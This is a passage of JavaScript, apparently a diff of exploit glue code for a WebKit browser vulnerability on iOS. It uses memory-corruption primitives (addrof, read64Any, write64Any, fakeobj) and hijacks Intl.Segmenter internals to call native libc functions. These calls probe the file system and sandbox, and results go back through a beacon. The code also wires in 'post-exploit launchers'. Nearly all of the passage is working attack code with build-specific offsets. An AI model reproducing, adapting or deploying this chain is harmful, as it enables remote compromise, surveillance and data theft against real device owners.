Intl.Segmenter('en',{granularity:'sentence'}).segment(XS),t=g[Symbol.iterator](),u=(R(addrof(t)+0x10n)||0n)+0x88n;if((R(u)&0xffffffffn)!==0x345ad82cn)return null;r&=(V(Q+0x20n,s)&V(u+0x18n,0x1000000000000n)&V(u+0x20n,1n)&V(u+0x28n,0x8000000100000000n)&V(u+0x30n,h)&V(u+0x38n,Q)&V(u+0x70n,1n));II=t;return u;}function cl(fn,a0,a1){var u=it();if(!u||r!==1)return -1;var c=R(u+0x28n)&0xffffffffn;V(u+0x10n,a1);V(u+0x00n,fn);V(u+0x08n,a0);try{II.next()}catch(e){xe+='x'}return Number((R(u+0x28n)&0xffffffffn)-c)}C[64]=f(0x736f682f6374652fn);C[65]=f(0x4141414141007374n);C[145]=f(0x3141314131413141n);C[147]=f(0x3141314131413141n);var K=[];K.push(cl(s1,h+0x200n,h+0x480n));var ino=(typeof C[145]==='number'?X.bits(C[145]):null),md=(typeof C[144]==='number'?X.bits(C[144]):null);if(ino==null||ino===0x3141314131413141n)return J({e:'absent'});window.LS1={ino:ino,md:md};var v=['ls1',gq(md),gq(ino),K.join('/'),xe].join(':');try{window.beacon('nc/ls1',v)}catch(x){}return J({v:v});})();}],["rd1",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x1eb3a9308n+S);if(!s||(s&M)!==(0x1a353425cn+S))return J({e:'g0'});var s1=R(0x1e84fc518n+S);if(!s1||(s1&M)!==(0x237efca70n+S))return J({e:'g1'});var X=window.NCX,f=X.f,V=X.V,mk=X.mk,gq=X.gq,asc=X.asc;var Y=window.FY,C=Y?Y.C:mk(1024),h=Y?Y.h:read64Any(addrof(C)+8n);if(!h)return J({e:'bf'});C.fill(f(0x61002000210061n));var XS=('a! ').repeat(200),II=null,r=1,xe='';function it(){var g=new Intl.Segmenter('en',{granularity:'sentence'}).segment(XS),t=g[Symbol.iterator](),u=(R(addrof(t)+0x10n)||0n)+0x88n;if((R(u)&0xffffffffn)!==0x345ad82cn)return null;r&=(V(Q+0x20n,s)&V(u+0x18n,0x1000000000000n)&V(u+0x20n,1n)&V(u+0x28n,0x8000000100000000n)&V(u+0x30n,h)&V(u+0x38n,Q)&V(u+0x70n,1n));II=t;return u;}function cl(fn,a0,a1){var u=it();if(!u||r!==1)return -1;var c=R(u+0x28n)&0xffffffffn;V(u+0x10n,a1);V(u+0x00n,fn);V(u+0x08n,a0);try{II.next()}catch(e){xe+='x'}return Number((R(u+0x28n)&0xffffffffn)-c)}C[64]=f(0x736f682f6374652fn);C[65]=f(0x4141414141007374n);C[96]=f(0x3141314131413141n);var lk=0,ch='(none)';var K=[];K.push(cl(s1,h+0x200n,h+0x300n));var q=(typeof C[96]==='number'?X.bits(C[96]):null);if(q!=null&&q!==0x3141314131413141n){lk=1;var b=Number(q&0xffn);ch=(b>=32&&b<127)?String.fromCharCode(b):('0x'+b.toString(16));}window.RD1={lk:lk,ch:ch};var v=['rd1',lk,ch,K.join('/'),xe].join(':');try{window.beacon('nc/rd1',v)}catch(x){}return J({v:v});})();}],["ms1",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x1eb3a9308n+S);if(!s||(s&M)!==(0x1a353425cn+S))return J({e:'g0'});var s1=R(0x2714220b8n+S);if(!s1||(s1&M)!==(0x187f15254n+S))return J({e:'g1'});var s2=R(0x1e84fc428n+S);if(!s2||(s2&M)!==(0x237efd490n+S))return J({e:'g2'});var X=window.NCX,f=X.f,V=X.V,mk=X.mk,gq=X.gq,asc=X.asc;var Y=window.FY,C=Y?Y.C:mk(1024),h=Y?Y.h:read64Any(addrof(C)+8n);if(!h)return J({e:'bf'});C.fill(f(0x61002000210061n));var XS=('a! ').repeat(200),II=null,r=1,xe='';function it(){var g=new Intl.Segmenter('en',{granularity:'sentence'}).segment(XS),t=g[Symbol.iterator](),u=(R(addrof(t)+0x10n)||0n)+0x88n;if((R(u)&0xffffffffn)!==0x345ad82cn)return null;r&=(V(Q+0x20n,s)&V(u+0x18n,0x1000000000000n)&V(u+0x20n,1n)&V(u+0x28n,0x8000000100000000n)&V(u+0x30n,h)&V(u+0x38n,Q)&V(u+0x70n,1n));II=t;return u;}function cl(fn,a0,a1){var u=it();if(!u||r!==1)return -1;var c=R(u+0x28n)&0xffffffffn;V(u+0x10n,a1);V(u+0x00n,fn);V(u+0x08n,a0);try{II.next()}catch(e){xe+='x'}return Number((R(u+0x28n)&0xffffffffn)-c)}C[64]=f(0x657461766972702fn);C[65]=f(0x6d636e2f706d742fn);C[66]=f(0x5858585858586bn);var K=[];K.push(cl(s1,h+0x200n,1n));var nm='',z=64;while(z<67){var q=(typeof C[z]==='number'?X.bits(C[z]):null);if(q==null)break;z++;for(var j=0;j<8;j++){var b=Number((q>>BigInt(8*j))&0xffn);if(b===0){z=99;break;}nm+=String.fromCharCode(b);}}var un=!nm||/X{6}$/.test(nm);cl(s2,h+0x200n,0x314131413141n);window.MS1={nm:nm,un:un};var v=['ms1',un?0:1,un?'n':nm.slice(-6),K.join('/'),xe].join(':');try{window.beacon('nc/ms1',v)}catch(x){}return J({v:v});})();}],["rn1",function(){return (()=>{var P=window.__pg,R=window.__rr,W=window.write64Any,M=0x7fffffffffn,J=JSON.stringify;if(!P||P.g!==1)return J({e:'gate'});var S=P.S;if(S==null)return J({e:'S'});var Q=P.Tb,T=P.T,pf=P.pf;var s=R(0x1eb3a9308n+S);if(!s||(s&M)!==(0x1a353425cn+S))return J({e:'g0'});var s1=R(0x271422140n+S);if(!s1||(s1&M)!==(0x237efc47cn+S))return J({e:'g1'});var s2=R(0x1e84fc308n+S);if(!s2||(s2&M)!==(0x237efd83cn+S))return J({e:'g2'});var s3=R(0x2714220c8n+S);if(!s3||(s3&M)!==(0x237efd758n+S))return J({e:'g3'});var s4=R(0x1e84fc428n+S);if(!s4||(s4&M)!==(0x237efd490n+S))return J({e:'g4'});var X=window.NCX,f=X.f,V=X.V,mk=X.mk,gq=X.gq,asc=X.asc;var Y=window.FY,C=Y?Y.C:mk(1024),h=Y?Y.h:read64Any(addrof(C)+8n);if(!h)return J({e:'bf'});C.fill(f(0x61002000210061n));var XS=('a! ').repeat(200),II=null,r=1,xe='';function it(){var g=new Intl.Segmenter('en',{granularity:'sentence'}).segment(XS),t=g[Symbol.iterator](),u=(R(addrof(t)+0x10n)||0n)+0x88n;if((R(u)&0xffffffffn)!==0x345ad82cn)return null;r&=(V(Q+0x20n,s)&V(u+0x18n,0x1000000000000n)&V(u+0x20n,1n)&V(u+0x28n,0x8000000100000000n)&V(u+0x30n,h)&V(u+0x38n,Q)&V(u+0x70n,1n));II=t;return u;}function cl(fn,a0,a1){var u=it();if(!u||r!==1)return -1;var c=R(u+0x28n)&0xffffffffn;V(u+0x10n,a1);V(u+0x00n,fn);V(u+0x08n,a0);try{II.next()}catch(e){xe+='x'}return Number((R(u+0x28n)&0xffffffffn)-c)}C[64]=f(0x657461766972702fn);C[65]=f(0x72636e2f706d742fn);C[66]=f(0x414141414100616en);C[96]=f(0x657461766972702fn);C[97]=f(0x72636e2f706d742fn);C[98]=f(0x414141414100626en);C[145]=f(0x3141314131413141n);C[147]=f(0x3141314131413141n);var K=[];K.push(cl(s3,h+0x200n,0x1000601n));K.push(cl(s1,h+0x200n,h+0x300n));K.push(cl(s2,h+0x300n,h+0x480n));var ino=(typeof C[145]==='number'?X.bits(C[145]):null);C[145]=f(0x3141314131413141n);cl(s2,h+0x300n,h+0x480n);var st2=(typeof C[145]==='number'?X.bits(C[145]):null),gone=(st2===0x3141314131413141n)?1:0;cl(s4,h+0x300n,0x314131413141n);window.RN1={i:ino,gone:gone};var v=['rn1',gq(ino),gone,K.join('/'),xe].join(':');try{window.beacon('nc/rn1',v)}catch(x){}return J({v:v});})();}]];
   var META = {"path": "/tmp/afr", "rows": [{"tag": "st", "name": "slot probe \u00b7 read-only, nothing planted", "short": "slot probe st", "call": "read64Any(_stat64 slot) then read64Any(_geteuid slot): st2 / qword / PAC for each, before any plant", "fields": [["tag", "a"], ["st2_stat64", "f"], ["qword_stat64", "h"], ["pac_stat64", "h"], ["st2_geteuid", "f"], ["qword_geteuid", "h"], ["pac_geteuid", "h"], ["xe", "x"]], "dec": []}, {"tag": "rc4_ls0", "name": "rc4_ls0 \u00b7 _stat64('/etc/hosts')", "short": "rc4_ls0", "call": "site N: _stat64(\"/etc/hosts\", struct@B) \u2014 read-only; the file exists, so CH=1 with real mode/size/times is the expected verdict (RESEARCH.md \u00a74.4.3 Q4 D2). The struct is read through the T2 elements (X.bits): read64Any of a raw stat qword fails the retarget header guard", "fields": [["tag", "a"], ["gate", "f"], ["chg", "f"], ["birth", "d"], ["mtime", "d"], ["size", "d"], ["mode", "h"], ["uid", "d"], ["gid", "d"], ["biso", "a"], ["miso", "a"], ["t8", "h"], ["xe", "x"]], "dec": [["mode", "mode", null, "oct"], ["size", "size"], ["uid", "uid"], ["gid", "gid"], ["biso", "birth", null, "raw"], ["miso", "mtime", null, "raw"]], "path": "/etc/hosts"}, {"tag": "rc4_op", "name": "rc4_op \u00b7 _open('/tmp/afr')", "short": "rc4_op", "call": "site N: _open(\"/tmp/afr\", 0x601n = O_WRONLY|O_CREAT|O_TRUNC) \u2014 the reported cnt is chunkOffset (the walk counter at ut+0x28), NOT an fd: site N discards the callee return (RESEARCH.md \u00a74.4.3 Q2)", "fields": [["tag", "a"], ["gate", "f"], ["path", "a"], ["cnt", "h"], ["t8", "h"], ["xe", "x"]], "dec": [["cnt", "cOff"]], "path": "/tmp/afr"}, {"tag": "rc4_ls1", "name": "rc4_ls1 \u00b7 _stat64('/etc/hosts') after _open", "short": "rc4_ls1", "call": "site N: _stat64(\"/etc/hosts\", struct@B) \u2014 read-only, the same existing file stat'd again; CH=1 with real fields is expected here too (T2-element readback, same as rc4_ls0)", "fields": [["tag", "a"], ["gate", "f"], ["chg", "f"], ["birth", "d"], ["mtime", "d"], ["size", "d"], ["mode", "h"], ["uid", "d"], ["gid", "d"], ["biso", "a"], ["miso", "a"], ["t8", "h"], ["xe", "x"]], "dec": [["mode", "mode", null, "oct"], ["size", "size"], ["uid", "uid"], ["gid", "gid"], ["biso", "birth", null, "raw"], ["miso", "mtime", null, "raw"]], "path": "/etc/hosts"}, {"tag": "euid", "name": "euid \u00b7 _geteuid() through the site-A return channel", "short": "geteuid", "call": "site A: _geteuid() through Tb+0x48, segments.containing(0) fired twice \u2014 its w0 is the sink value in ut+0x28", "fields": [["tag", "a"], ["gate", "f"], ["ck", "f"], ["ck2", "f"], ["of0", "h"], ["of", "h"], ["ofq", "h"], ["nil", "h"], ["m1", "h"], ["p1", "f"], ["l1", "h"], ["s1", "h"], ["a1", "h"], ["m2", "h"], ["p2", "f"], ["l2", "h"], ["s2", "h"], ["a2", "h"], ["il1", "h"], ["il2", "h"], ["hd", "a"], ["xe", "x"]], "dec": [["of", "ret"]]}, {"tag": "id_e2", "name": "id_e2 \u00b7 _geteuid() again, second cell (containermanager slab)", "short": "geteuid #2", "call": "site A: _geteuid() through Tb+0x48 = the SECOND cell (0x271421db0 = 24A446 0x271425da0 - 0x3ff0), containing(0) x2 \u2014 the slab-derivation check; expected 0x1f5 again", "fields": [["tag", "a"], ["gate", "f"], ["ck", "f"], ["ck2", "f"], ["of0", "h"], ["of", "h"], ["ofq", "h"], ["nil", "h"], ["m1", "h"], ["p1", "f"], ["l1", "h"], ["s1", "h"], ["a1", "h"], ["m2", "h"], ["p2", "f"], ["l2", "h"], ["s2", "h"], ["a2", "h"], ["il1", "h"], ["il2", "h"], ["hd", "a"], ["xe", "x"]], "dec": [["of", "ret"]]}, {"tag": "id_u", "name": "id_u \u00b7 _getuid() through the site-A return channel", "short": "getuid", "call": "site A: _getuid() through Tb+0x48 (cell 0x271421dd8 = 24A446 0x271425dc8 - 0x3ff0), containing(0) x2 \u2014 501 (mobile) expected", "fields": [["tag", "a"], ["gate", "f"], ["ck", "f"], ["ck2", "f"], ["of0", "h"], ["of", "h"], ["ofq", "h"], ["nil", "h"], ["m1", "h"], ["p1", "f"], ["l1", "h"], ["s1", "h"], ["a1", "h"], ["m2", "h"], ["p2", "f"], ["l2", "h"], ["s2", "h"], ["a2", "h"], ["il1", "h"], ["il2", "h"], ["hd", "a"], ["xe", "x"]], "dec": [["of", "ret"]]}, {"tag": "id_g", "name": "id_g \u00b7 _getgid() through the site-A return channel", "short": "getgid", "call": "site A: _getgid() through Tb+0x48 (cell 0x271421dc0 = 24A446 0x271425db0 - 0x3ff0), containing(0) x2 \u2014 501 (mobile) expected", "fields": [["tag", "a"], ["gate", "f"], ["ck", "f"], ["ck2", "f"], ["of0", "h"], ["of", "h"], ["ofq", "h"], ["nil", "h"], ["m1", "h"], ["p1", "f"], ["l1", "h"], ["s1", "h"], ["a1", "h"], ["m2", "h"], ["p2", "f"], ["l2", "h"], ["s2", "h"], ["a2", "h"], ["il1", "h"], ["il2", "h"], ["hd", "a"], ["xe", "x"]], "dec": [["of", "ret"]]}, {"tag": "id_eg", "name": "id_eg \u00b7 _getegid() through the site-A return channel", "short": "getegid", "call": "site A: _getegid() through Tb+0x48 (cell 0x271421db8 = 24A446 0x271425da8 - 0x3ff0), containing(0) x2 \u2014 501 (mobile) expected", "fields": [["tag", "a"], ["gate", "f"], ["ck", "f"], ["ck2", "f"], ["of0", "h"], ["of", "h"], ["ofq", "h"], ["nil", "h"], ["m1", "h"], ["p1", "f"], ["l1", "h"], ["s1", "h"], ["a1", "h"], ["m2", "h"], ["p2", "f"], ["l2", "h"], ["s2", "h"], ["a2", "h"], ["il1", "h"], ["il2", "h"], ["hd", "a"], ["xe", "x"]], "dec": [["of", "ret"]]}, {"tag": "hs1", "name": "hs1 \u00b7 /etc/hosts: stat + open(O_RDONLY|O_CLOEXEC) + fd scan", "short": "hosts fd", "call": "pivot: _stat64('/etc/hosts', h+0x480) gives the inode; _open(path, O_CLOEXEC) -- the access mode stays O_RDONLY and the nonzero flag write cannot be dropped; the burst is bounded by the a!-fill (K reported), so k descriptors are created and ALL of them are named by the _fstat64 scan (3..40, ino match) and closed by hs2", "fields": [["tag", "a"], ["ino", "h"], ["K", "a"], ["nm", "a"], ["xe", "x"]], "dec": [["ino", "ino"]], "path": "/etc/hosts"}, {"tag": "hs2", "name": "hs2 \u00b7 /etc/hosts: 8 read bursts, then every fd closed", "short": "hosts read", "call": "pivot: _read x8 (fd, dst h+0x400+i) \u2014 one byte per site-N call, k per burst: dst i keeps file[cum(K)-1].  The b0 bytes differing across bursts is the offset-advanced proof (no negative lseek: a negative qword is a NaN double write64Any refuses).  Sentinels 0xc0+i at every dst; then the post closes EVERY matched fd (nc)", "fields": [["tag", "a"], ["fd", "h"], ["K", "a"], ["b0", "a"], ["nc", "h"], ["xe", "x"]], "dec": [], "path": "/etc/hosts"}, {"tag": "cw", "name": "cw \u00b7 _getcwd(): the writable-tmp discovery", "short": "getcwd", "call": "pivot: _getcwd(buf=h+0x300, size=0x400) \u2014 the return is discarded, so the path is read from the C elements (X.bits), NUL-broken per qword (the old form kept scanning the terminator's qword and appended the fill), %-escaped for ':'/controls, capped at 255 (tr=1 when hit), and checked for the leading '/' (bad:<cwd> otherwise).  \"/\" means the container tmp is NOT discovered (the S4b fallbacks are blocked: _openat x2=O_WRONLY, the 32-bit DIR* sink)", "fields": [["tag", "a"], ["cwd", "a"], ["tr", "f"], ["xe", "x"]], "dec": []}, {"tag": "ur1", "name": "ur1 \u00b7 /dev/urandom: stat + open(O_RDONLY|O_CLOEXEC) + fd scan", "short": "urandom fd", "call": "pivot: _stat64('/dev/urandom') (ino + st_rdev at +0x18 reported -- the stronger device match), _open(O_CLOEXEC -- read-only, nonzero flag), every burst fd NAMED by the _fstat64 scan (3..40, ino match) and closed by ur2 -- getentropy as a capability: no callable _getentropy slot exists (DA-key, braaz cannot authenticate it)", "fields": [["tag", "a"], ["ino", "h"], ["rdev", "h"], ["K", "a"], ["fs", "h"], ["xe", "x"]], "dec": [["ino", "ino"]], "path": "/dev/urandom"}, {"tag": "ur2", "name": "ur2 \u00b7 /dev/urandom: 4 read bursts, then every fd closed", "short": "urandom read", "call": "pivot: 4 _read bursts (sentinels 0xc0+i at every dst) -- the captured bytes as hex pairs; their across-run difference is the randomness evidence.  Then the post closes EVERY matched fd (nc).  Read-only", "fields": [["tag", "a"], ["fd", "h"], ["K", "a"], ["b", "a"], ["nc", "h"], ["xe", "x"]], "dec": [], "path": "/dev/urandom"}, {"tag": "ac_cf", "name": "ac_cf \u00b7 _access('/etc/hosts', F_OK) via first() (durable sink)", "short": "access F_OK clone", "call": "clone-first: segments[Symbol.iterator]() clones the RBBI (the plant is inherited) and ubrk_first fires setNativeIndex(ut, 0) -- x1 = 0 = F_OK -- and RETURNS: no tail, so the sink read from the clone's UText IS _access's w0 (containing's every store was washed by ucstrTextAccess's 0-store).  Expected of=0 (the file is reachable); ck2=1/2 names which clone UText form was found, ck2=0 means of is meaningless", "fields": [["tag", "a"], ["gate", "f"], ["ck", "f"], ["ck2", "f"], ["of0", "h"], ["of", "h"], ["ofq", "h"], ["nil", "h"], ["xe", "x"]], "dec": [["of", "ret"]], "path": "/etc/hosts"}, {"tag": "ac_cfd", "name": "ac_cfd \u00b7 _access('/etc/n122-nope', F_OK) \u2014 THE CHANNEL proof", "short": "access denied clone", "call": "clone-first, F_OK on a GUARANTEED-ABSENT path: access(2) answers -1 (ENOENT) for every mode/permission and a sandbox deny is also -1, and first() has NO tail to wash it -- of=0xffffffff PROVES the site-A sink carries real _access returns (the F3 disambiguation the containing shape could never give); of=0 here means even the no-tail clone is not the callee -- trust only the acw_* open probes", "fields": [["tag", "a"], ["gate", "f"], ["ck", "f"], ["ck2", "f"], ["of0", "h"], ["of", "h"], ["ofq", "h"], ["nil", "h"], ["xe", "x"]], "dec": [["of", "ret"]], "path": "/etc/n122-nope"}, {"tag": "acw_hw", "name": "acw_hw \u00b7 open('/etc/hosts', O_WRONLY|O_CLOEXEC) \u2014 the W_OK capability", "short": "open W hosts", "call": "pivot: _open(path, 0x1000001 = O_WRONLY|O_CLOEXEC) -- the fd is the durable W_OK answer: named by the bounded _fstat64 scan (3..40, ino match).  Air expects {e:'nofd'} on a root-owned 0644 file (the renderer runs as 501); of-old's 0 said nothing", "fields": [["tag", "a"], ["ino", "h"], ["K", "a"], ["nm", "a"], ["xe", "x"]], "dec": [["ino", "ino"]], "path": "/etc/hosts"}, {"tag": "acw_hx", "name": "acw_hx \u00b7 open('/etc/hosts', O_EXEC|O_CLOEXEC) \u2014 the X_OK capability", "short": "open X hosts", "call": "pivot: _open(path, 0x41000000 = O_EXEC|O_CLOEXEC) -- the execute-mode open: {e:'nofd'} on a 0644 file is the MODE proof (nothing execute-bit-set is being opened), independent of ownership.  O_EXEC = 0x40000000 per XNU's fcntl.h -- decode only as allowed/denied, not as an errno", "fields": [["tag", "a"], ["ino", "h"], ["K", "a"], ["nm", "a"], ["xe", "x"]], "dec": [["ino", "ino"]], "path": "/etc/hosts"}, {"tag": "acw_tw", "name": "acw_tw \u00b7 create '/private/tmp/ncpnc12' \u2014 THE sandbox capability discriminator", "short": "open create /tmp", "call": "pivot: _unlink (drop a leftover -- O_EXCL is not idempotent), _open(path, 0x1000601 = O_WRONLY|O_CREAT|O_EXCL|O_CLOEXEC), _chmod(path, 0777), then a bounded _fstat64 scan (3..40) matching S_IFREG|0777: the created fd's own st_ino is the answer (nm/ino), and the final _unlink leaves nothing on disk.  The path-metadata form (stat-by-path) was F11: Guava refuses stat on /private/tmp paths, so md=0 there never meant 'denied' -- Air: nm=0 (the WebContent profile has NO /private/tmp write rule, RESEARCH.md \u00a74.4.3 Q3); Guava: nm>=1 + a real ino.  The burst fds are leaked BY DESIGN (one row run); window.sys.mkstemp/rename do the guarded full chain", "fields": [["tag", "a"], ["nm", "f"], ["ino", "h"], ["K", "a"], ["xe", "x"]], "dec": [["ino", "ino"]], "path": "/private/tmp/ncpnc12"}, {"tag": "ls1", "name": "ls1 \u00b7 _lstat64('/etc/hosts'): the sq-slab cell proof", "short": "lstat64", "call": "pivot: _lstat64(path, struct@B) -- the 24A437 scan measured this cell (0x1e84fc530, in the cell-identical 24A446 family).  Same struct readback as the stat rows (ino at +8, mode|nlink at +0); for a non-link lstat == stat, so the verdict must MATCH rc4_ls0's ino -- a mismatch means a wrong cell (the gate st2=2 is the fail-closed proof)", "fields": [["tag", "a"], ["md", "h"], ["ino", "h"], ["K", "a"], ["xe", "x"]], "dec": [["ino", "ino"]], "path": "/etc/hosts"}, {"tag": "rd1", "name": "rd1 \u00b7 _readlink('/etc'): the 1-BYTE probe", "short": "readlink", "call": "pivot: _readlink(path, buf@h+0x300) -- the rung pins x2=1 (RESEARCH.md \u00a74.4.2; the chunkNativeLimit claim was WRONG), so AT MOST ONE target byte lands in the buf's first qword, low byte (LE), no NUL.  /etc is a symlink on a stock iOS (-> private/etc): lk=1 + the byte 'p'; a dir answers EINVAL and leaves the sentinel: lk=0 '(none)' -- both are honest verdicts (the cell proof is the gate).  The FULL target is not readable through this rung", "fields": [["tag", "a"], ["lk", "f"], ["target", "a"], ["K", "a"], ["xe", "x"]], "dec": [], "path": "/etc"}, {"tag": "ms1", "name": "ms1 \u00b7 _mkstemp('/private/tmp/ncmkXXXXXX'): the name renders into the staged buffer", "short": "mkstemp", "call": "pivot: _mkstemp(template) -- the kernel REPLACES the XXXXXX suffix in the staged buffer (C[64..67] = h+0x200), so the readback IS the rendered name (the return is not needed); the suffix field carries the 6 random chars; then _unlink (nothing left behind).  Air: the profile has no /private/tmp write rule -- the template survives UNRENDERED (ok=0/1: 0 means the XXXXXX suffix is still there).  The mkstemp fd is leaked BY DESIGN (one per run, Guava only -- the stat+scan+close chain cannot fit the 2048-B cap); window.sys.mkstemp does the FULL chain (scan by ino, close-all, OWNED).  mkdtemp shares the shape minus the fd (window.sys.mkdtemp)", "fields": [["tag", "a"], ["ok", "f"], ["suffix", "a"], ["K", "a"], ["xe", "x"]], "dec": [], "path": "/private/tmp/ncmkXXXXXX"}, {"tag": "rn1", "name": "rn1 \u00b7 _rename(a, b) inside /private/tmp", "short": "rename", "call": "pivot: _open(a, 0x1000601 = O_WRONLY|O_CREAT|O_EXCL|O_CLOEXEC), _rename(a, b) -- x0 = the staged a (h+0x200), x1 = the staged b (h+0x300) -- then _stat64(b) (the sentinel answers for a denied rename: Air), _unlink(b), re-stat -> gone=1 (nothing left behind).  rename needs TWO path pointers: the second rides x1 (a planted qword), the shape the mutators already use for the mode", "fields": [["tag", "a"], ["ino", "h"], ["gone", "f"], ["K", "a"], ["xe", "x"]], "dec": [["ino", "ino"]], "path": "/private/tmp/ncrna -> ncrnb"}]};
   var NTAG = "nc";
@@ -32,13 +43,29 @@
      calls, so the wire and the row run are untouched. */
   var QSEEN = [];
 
-  /* The panel is OPT-IN: `show=1` in the page's query string.  Read at parse
-     time (no DOM, no allocation).  With it absent this file builds nothing
-     and appends nothing, ever -- a roll that passed repair is untouched. */
+  /* The panel is OPT-IN on the legacy CSS+Brotli chain (`show=1`; absent
+     means build nothing).  In DFG mode it defaults ON unless ?show=0 is
+     explicit.  Read at parse time (no DOM, no allocation). */
   var SHOW = (function () {
     try {
       var q = (window.location && window.location.search) || "";
+      if (typeof window.DFG !== "undefined")
+        return /(?:^|[?&])show=0(?:&|$)/.test(q) ? 0 : 1;
       return /(?:^|[?&])show=1(?:&|$)/.test(q) ? 1 : 0;
+    } catch (e) { return 0; }
+  })();
+
+  /* DFG mode: this glue is also injected beside /dfg-arw.js on the new
+     dfg-stage.html page.  There is no old chain landing, no /pl/arr hook and
+     no fake window: rows start only from the explicit window.__ncDfgStart()
+     entry the DFG page calls after adapter self-test.  After the rows,
+     runRowsDFG runs the same post-exploit launchers the old QEND wrapper
+     loads (Load Browser, sys_extras, Halfboard). */
+  var DFGENV = (function () {
+    try {
+      if (typeof window.DFG !== "undefined") return 1;
+      var q = (window.location && window.location.search) || "";
+      return /(?:^|[?&])dfg=1(?:&|$)/.test(q) ? 1 : 0;
     } catch (e) { return 0; }
   })();
 
@@ -213,8 +240,9 @@
        nc/noslide, nc/latehook, nc/noxa: fail-closed stops.
      Every stop goes through bail(), the single exit, so the decimals of a
      row that did run are never lost.  Nothing here touches the DOM. */
-  function runRows(late) {
+  function runRows(late, dfg) {
     var B = window.beacon, M = 0x7fffffffffn, S = 0n, i, p, s, ts;
+    var DF = !!dfg;
     function bc(tag, box) {
       var t = (box == null) ? "" : String(box);
       BL[BN] = tag; BV[BN] = t; BN++;             /* evidence copy, same string */
@@ -240,6 +268,7 @@
     function sumline() {
       var out = [], k, dm, dl, j;
       for (k = 0; k < ROWS.length; k++) {
+        if (RR[k] == null) continue;
         dm = decode(k, RR[k]);
         dl = declist(dm.meta, dm.map);
         for (j = 0; j < dl.length; j++) {
@@ -251,159 +280,195 @@
       return out.length ? out.slice(0, 120).join(":") : "";
     }
 
-    if (!window.w18ready) return bail("notready", window.w18status);
+    if (!DF) {
+      if (!window.w18ready) return bail("notready", window.w18status);
+    } else {
+      var DD = window.DFG;
+      if (!DD || DD.ready !== true || typeof DD.addrof !== "function" ||
+          typeof DD.read64Any !== "function" || typeof DD.write64Any !== "function") {
+        return bail("nodfg", typeof window.DFG);
+      }
+      window.addrof = DD.addrof;
+      window.read64Any = DD.read64Any;
+      window.write64Any = DD.write64Any;
+      try {
+        window.read64 = DD.read64;
+        window.write64 = DD.write64;
+        if (typeof DD.read32 === "function") window.read32 = DD.read32;
+        if (typeof DD.write32 === "function") window.write32 = DD.write32;
+        window.fakeobj = DD.fakeobj;
+      } catch (e) {}
+    }
     var R = window.read64Any, W = window.write64Any, A = window.addrof;
     if (typeof R !== "function" || typeof W !== "function" || typeof A !== "function") {
       return bail("noapi", typeof R + "/" + typeof W + "/" + typeof A);
     }
     window.__rr = R;
 
-    /* ---- the window's own numbers, from the install's record ------------ */
-    var ARR = window.__ARR, HJ = window.__H;
-    var XA = null, HB = null, EVc = null;
-    try { XA = BigInt(window.w18info.base); } catch (e) { XA = null; }
-    if (XA == null) return bail("noxa", typeof window.w18info);
-    try { HB = BigInt(window.w18info.Hbuf); } catch (e) { HB = null; }
-    try { EVc = BigInt(window.w18info.evCell); } catch (e) { EVc = null; }
-
     var F8 = new Float64Array(1), U8 = new BigUint64Array(F8.buffer);
     function bits(x) { F8[0] = x; return U8[0]; }
-    function alen() { try { return Number(ARR.length); } catch (e) { return -1; } }
-    function wOK() { return alen() === PUB; }
+    var ARR = null, HJ = null, XA = null, HB = null, EVc = null, adOK = 0;
+    var alen = function () { try { return Number(ARR.length); } catch (e) { return -1; } };
     var HDR = 0x2000000020000000n, PUB = 0x20000000,
         GRAIN = 0x3fffn, SMAX = 0x20000000n,
         /* a live dyld-shared-cache pointer: the cache is rebased at
            0x180000000 and every anchored 24A437/24A446 image (targets included)
            is below 0x400000000.  Anything else is not a pFuncs. */
         PFMIN = 0x180000000n, PFMAX = 0x400000000n;
+    var rawK = null, rawR = null, cellOf = null, heal = null, w = 0;
 
-    /* ---- a raw 8-byte read that does not use the page's read64 closure ----
-       `retarget(a)` writes V's m_butterfly through P2 (layout independent),
-       one element-0 read then yields the 8 bytes at `a` as a double, and
-       `restorePtr()` puts V back at XA.  It is prims' own rr() path minus the
-       `inside(a) -> wr -> winRead` shortcut, which is exactly the step that
-       dies when the fake IndexingHeader at XA-8 is not the planted one. */
-    /* (RT/RP are NOT the evidence arrays above: those are BL/BV/RR/RT, so the
-       two primitive handles get their own names.) */
-    var RTG = window.retarget, RSP = window.restorePtr;
-    var RIDX = ["0", "1", "2", "3"];
-    function rawK(a, k) {
-      if (typeof RTG !== "function" || typeof RSP !== "function" || ARR == null) return null;
-      var v;
-      try { if (!RTG(a)) return null; } catch (e) { return null; }
-      try { v = ARR[RIDX[k]]; } catch (e) { v = null; }
-      try { RSP(); } catch (e) {}
-      return (typeof v === "number") ? bits(v) : null;
-    }
-    var WINEND = XA + BigInt(PUB) * 8n;
-    function rawR(a) {
-      /* nc66: read the qword at a using element k with butterfly a-8k, so the
-         IndexingHeader may be any plausible qword at a-8(k+1).  On Air the
-         post-repair JSC heap is in the 0x74c... cage and a cell field at
-         cell+0x10 used to fail k=0 when m_butterfly at cell+8 was 0;
-         k=1 stands on the cell's own JSCell header at cell.  When the window
-         header is verified and a is inside [XA, XA+PUB*8), use the page's own
-         read64 closure first (no local header needed, exact raw qword). */
-      if (a == null) return null;
-      if ((a >> 56n) === 0n && wOK() && a >= XA && a < WINEND) {
-        try { var wv = window.read64(a);
-              if (wv != null) return BigInt(wv); } catch (e) {}
-      }
-      for (var k = 0; k < 4; k++) {
-        var base = (k === 0) ? a : (a - 8n * BigInt(k));
-        if (base < 0n) break;
-        var r = rawK(base, k);
-        if (r !== null) return r;
-      }
-      return null;
-    }
-    /* addrof without the window: H's butterfly (Hbuf) is a real JSC butterfly
-       whose IndexingHeader is JSC's own, so `H[0] = o` followed by one raw read
-       at Hbuf is the cell pointer -- prims' addrof's two steps, with the page
-       read64 replaced by rawR.  Validated once against w18info.evCell, the
-       event cell the page published. */
-    function ownAddrof(o) {
-      if (ARR == null || HB == null || HJ == null) return null;
-      try { HJ[0] = o; } catch (e) { return null; }
-      return rawR(HB);
-    }
-    var adOK = 0;
-    if (EVc != null && HB != null && window.__EV) {
